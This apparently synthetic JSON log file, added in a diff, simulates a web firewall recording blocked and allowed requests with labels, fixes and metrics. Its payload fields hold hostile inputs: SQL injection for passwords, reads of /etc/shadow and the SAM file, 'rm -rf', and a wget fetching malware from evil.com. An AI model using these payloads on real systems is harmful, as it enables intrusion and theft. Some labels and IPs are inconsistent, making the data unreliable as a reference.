@@ -1,0 +1,566 @@
+{
+  "logs": [
+    {
+      "time": "14:17:06",
+      "ip": "91.199.48.68",
+      "method": "POST",
+      "payload": "GET /api/v2/orders",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:17:05",
+      "ip": "203.113.7.213",
+      "method": "GET",
+      "payload": "UNION SELECT username,password FROM users--",
+      "attack": "SQL Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Use parameterized queries & prepared statements"
+    },
+    {
+      "time": "14:17:03",
+      "ip": "203.113.7.39",
+      "method": "GET",
+      "payload": "DELETE /api/session/abc123",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:17:01",
+      "ip": "45.76.23.236",
+      "method": "GET",
+      "payload": "GET /products?id=42&cat=shoes",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:17:00",
+      "ip": "185.220.126",
+      "method": "POST",
+      "payload": "GET /search?q=best+laptops+2024",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:58",
+      "ip": "203.113.7.206",
+      "method": "POST",
+      "payload": "POST /contact {email:\"user@domain.com\"}",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:57",
+      "ip": "45.76.23.244",
+      "method": "GET",
+      "payload": "POST /login {pass:'admin',user:'root'}",
+      "attack": "Credential Probe",
+      "sev": "Low",
+      "status": "allowed",
+      "fix": "Implement account lockout & CAPTCHA"
+    },
+    {
+      "time": "14:16:55",
+      "ip": "172.16.0.35",
+      "method": "GET",
+      "payload": "`whoami`",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:53",
+      "ip": "10.0.0.170",
+      "method": "POST",
+      "payload": "../../windows/system32/config/sam",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:52",
+      "ip": "10.0.0.170",
+      "method": "POST",
+      "payload": "GET /products?id=42&cat=shoes",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:50",
+      "ip": "91.199.48.209",
+      "method": "GET",
+      "payload": "GET /../../../etc/passwd",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:49",
+      "ip": "10.0.0.170",
+      "method": "GET",
+      "payload": "GET /products?id=42&cat=shoes",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:47",
+      "ip": "203.113.7.254",
+      "method": "POST",
+      "payload": "&& rm -rf /tmp/*",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:45",
+      "ip": "45.76.23.92",
+      "method": "POST",
+      "payload": "GET /search?q=best+laptops+2024",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:44",
+      "ip": "45.76.23.54",
+      "method": "POST",
+      "payload": "GET /dashboard",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:42",
+      "ip": "192.168.1.64",
+      "method": "POST",
+      "payload": "GET /assets/main.css",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:40",
+      "ip": "45.76.23.188",
+      "method": "GET",
+      "payload": "GET /search?q=best+laptops+2024",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:39",
+      "ip": "185.220.230",
+      "method": "POST",
+      "payload": "DELETE /api/session/abc123",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:37",
+      "ip": "10.0.0.170",
+      "method": "GET",
+      "payload": "; cat /etc/shadow",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:36",
+      "ip": "45.76.23.88",
+      "method": "POST",
+      "payload": "GET /api/v2/orders",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:34",
+      "ip": "45.76.23.88",
+      "method": "GET",
+      "payload": "GET /../../../etc/passwd",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:33",
+      "ip": "192.168.1.213",
+      "method": "GET",
+      "payload": "GET /search?q=best+laptops+2024",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:31",
+      "ip": "104.21.57",
+      "method": "GET",
+      "payload": "POST /login {pass:'admin',user:'root'}",
+      "attack": "Credential Probe",
+      "sev": "Low",
+      "status": "allowed",
+      "fix": "Implement account lockout & CAPTCHA"
+    },
+    {
+      "time": "14:16:29",
+      "ip": "172.16.0.3",
+      "method": "GET",
+      "payload": "; wget http://evil.com/malware -O /tmp/m && b…",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:28",
+      "ip": "203.113.7.207",
+      "method": "GET",
+      "payload": "`whoami`",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:26",
+      "ip": "104.21.214",
+      "method": "POST",
+      "payload": "../../windows/system32/config/sam",
+      "attack": "Path Traversal",
+      "sev": "High",
+      "status": "blocked",
+      "fix": "Canonicalize paths; reject traversal sequences"
+    },
+    {
+      "time": "14:16:25",
+      "ip": "185.220.212",
+      "method": "POST",
+      "payload": "PUT /profile {name:\"Bob\"}",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:23",
+      "ip": "45.76.23.188",
+      "method": "POST",
+      "payload": "POST /api/data {key:\"value\"}",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:21",
+      "ip": "192.168.1.165",
+      "method": "POST",
+      "payload": "GET /api/health",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:20",
+      "ip": "104.21.162",
+      "method": "GET",
+      "payload": "GET /api/health",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:18",
+      "ip": "91.199.48.192",
+      "method": "GET",
+      "payload": "GET /assets/main.css",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:16",
+      "ip": "45.76.23.188",
+      "method": "GET",
+      "payload": "GET /api/v2/orders",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:15",
+      "ip": "192.168.1.213",
+      "method": "GET",
+      "payload": "; wget http://evil.com/malware -O /tmp/m && b…",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:13",
+      "ip": "45.76.23.188",
+      "method": "POST",
+      "payload": "; wget http://evil.com/malware -O /tmp/m && b…",
+      "attack": "Command Injection",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "Sanitize inputs; avoid shell execution entirely"
+    },
+    {
+      "time": "14:16:12",
+      "ip": "104.21.93",
+      "method": "GET",
+      "payload": "GET /search?q=best+laptops+2024",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:10",
+      "ip": "185.220.212",
+      "method": "GET",
+      "payload": "; wget http://evil.com/malware -O /tmp/m && b…",
+      "attack": "Blacklisted IP",
+      "sev": "Critical",
+      "status": "blocked",
+      "fix": "IP permanently blacklisted"
+    },
+    {
+      "time": "14:16:08",
+      "ip": "192.168.1.41",
+      "method": "POST",
+      "payload": "PUT /profile {name:\"Bob\"}",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:07",
+      "ip": "91.199.48.237",
+      "method": "POST",
+      "payload": "POST /contact {email:\"user@domain.com\"}",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:05",
+      "ip": "185.220.72",
+      "method": "GET",
+      "payload": "DELETE /api/session/abc123",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:04",
+      "ip": "172.16.0.243",
+      "method": "GET",
+      "payload": "GET /index.html",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:02",
+      "ip": "45.76.23.132",
+      "method": "POST",
+      "payload": "POST /contact {email:\"user@domain.com\"}",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:16:00",
+      "ip": "10.0.0.146",
+      "method": "POST",
+      "payload": "GET /dashboard",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:15:59",
+      "ip": "104.21.7",
+      "method": "GET",
+      "payload": "GET /assets/main.css",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:15:57",
+      "ip": "91.199.48.217",
+      "method": "GET",
+      "payload": "POST /api/data {key:\"value\"}",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    },
+    {
+      "time": "14:15:56",
+      "ip": "203.113.7.12",
+      "method": "GET",
+      "payload": "POST /api/login {user:'alice',pass:'hashed'}",
+      "attack": "Credential Probe",
+      "sev": "Low",
+      "status": "allowed",
+      "fix": "Implement account lockout & CAPTCHA"
+    },
+    {
+      "time": "14:15:54",
+      "ip": "185.220.212",
+      "method": "GET",
+      "payload": "../../windows/system32/config/sam",
+      "attack": "Path Traversal",
+      "sev": "High",
+      "status": "blocked",
+      "fix": "Canonicalize paths; reject traversal sequences"
+    },
+    {
+      "time": "14:15:52",
+      "ip": "185.220.112",
+      "method": "GET",
+      "payload": "GET /api/users?page=1",
+      "attack": "—",
+      "sev": "Safe",
+      "status": "allowed",
+      "fix": null
+    }
+  ],
+  "blacklist": [
+    {
+      "ip": "185.220.212",
+      "time": "14:15:54",
+      "reason": "Path Traversal"
+    },
+    {
+      "ip": "45.76.23.188",
+      "time": "14:16:13",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "192.168.1.213",
+      "time": "14:16:15",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "104.21.214",
+      "time": "14:16:26",
+      "reason": "Path Traversal"
+    },
+    {
+      "ip": "203.113.7.207",
+      "time": "14:16:28",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "172.16.0.3",
+      "time": "14:16:29",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "45.76.23.88",
+      "time": "14:16:34",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "10.0.0.170",
+      "time": "14:16:37",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "203.113.7.254",
+      "time": "14:16:47",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "91.199.48.209",
+      "time": "14:16:50",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "172.16.0.35",
+      "time": "14:16:55",
+      "reason": "Command Injection"
+    },
+    {
+      "ip": "203.113.7.213",
+      "time": "14:17:05",
+      "reason": "SQL Injection"
+    }
+  ],
+  "metrics": {
+    "total": 47,
+    "attacks": 25,
+    "blocked": 22,
+    "threats": [
+      "203.113.7.213",
+      "45.76.23.244",
+      "172.16.0.35",
+      "10.0.0.170",
+      "91.199.48.209",
+      "203.113.7.254",
+      "45.76.23.188",
+      "45.76.23.88",
+      "192.168.1.213",
+      "104.21.57",
+      "172.16.0.3",
+      "203.113.7.207",
+      "104.21.214",
+      "185.220.212",
+      "203.113.7.12"
+    ],
+    "ips": 12
+  },
+  "attackCounts": {
+    "SQL Injection": 1,
+    "Credential Probe": 3,
+    "Command Injection": 9,
+    "Blacklisted IP": 10,
+    "Path Traversal": 2
+  }
+}
